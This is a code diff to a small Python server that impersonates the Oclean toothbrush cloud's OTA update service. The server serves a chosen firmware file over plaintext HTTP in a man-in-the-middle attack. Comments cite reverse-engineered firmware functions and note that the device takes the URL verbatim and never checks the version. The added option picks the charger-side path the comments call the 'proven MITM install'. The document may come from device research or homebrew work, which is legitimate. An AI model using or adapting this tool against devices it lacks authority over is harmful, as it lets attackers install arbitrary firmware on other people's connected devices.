@@ -40,6 +40,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 FW_PATH = None
 VERSION = "1.3.3.7"
 SELF_HOST = None        # "ip:port" the brush used to reach us; filled per-request
+APP_DOWN = True         # isAppDown value in the OTAUpGrade reply (see --app-down)
 
 OTA_FILE_RE = re.compile(r"/ota\.bin$", re.IGNORECASE)
 
@@ -66,7 +67,10 @@ def _ota_reply(host_hdr):
         "code": 0,
         "msg": "Success",
         "data": {
-            "isAppDown": True,      # -> FUN_42011978 queues device-side OTA (code 6)
+            # true  -> FUN_42011978 auto-queues the download, but only off-charger at idle expiry.
+            # false -> shows the update prompt (screen 97); a short button press starts it.
+            #          This is the charger-side path the proven MITM install used.
+            "isAppDown": APP_DOWN,
             "otaFilePath": f"http://{host}/ota.bin",   # used verbatim; http:// = plaintext
             "newOTAVersion": VERSION,                  # never compared by the device
             # harmless extras the production cloud sends; the parser ignores unknown fields
@@ -168,7 +172,7 @@ class Handler(BaseHTTPRequestHandler):
 
 
 def main():
-    global FW_PATH, VERSION, SELF_HOST
+    global FW_PATH, VERSION, SELF_HOST, APP_DOWN
     ap = argparse.ArgumentParser(description="Minimal Oclean OTA server (stdlib only).")
     ap.add_argument("--bind", default="0.0.0.0")
     ap.add_argument("--port", type=int, default=8080)
@@ -177,6 +181,10 @@ def main():
     ap.add_argument("--version", default="1.3.3.7", help="newOTAVersion to advertise (cosmetic)")
     ap.add_argument("--self-host", help='how the brush reaches us, "ip:port"; '
                                         "default: the request Host header")
+    ap.add_argument("--app-down", choices=["true", "false"], default="false",
+                    help='isAppDown in the OTAUpGrade reply. "false" (default) = charger path, '
+                         'update prompt + button press (the proven MITM path). '
+                         '"true" = off-charger auto-download at idle expiry.')
     args = ap.parse_args()
 
     if not os.path.isfile(args.fw):
@@ -189,10 +197,14 @@ def main():
     FW_PATH = args.fw
     VERSION = args.version
     SELF_HOST = args.self_host
+    APP_DOWN = (args.app_down == "true")
     srv = ThreadingHTTPServer((args.bind, args.port), Handler)
     print(f"[*] serving {args.fw} ({os.path.getsize(args.fw)} bytes) on "
           f"http://{args.bind}:{args.port}")
     print(f"[*] set the brush host to  http://<this-ip>:{args.port}")
+    print(f"[*] isAppDown={str(APP_DOWN).lower()}  "
+          + ("(off-charger auto-download at idle expiry)" if APP_DOWN
+             else "(charger path: brush shows update prompt, press the button to start)"))
     try:
         srv.serve_forever()
     except KeyboardInterrupt:
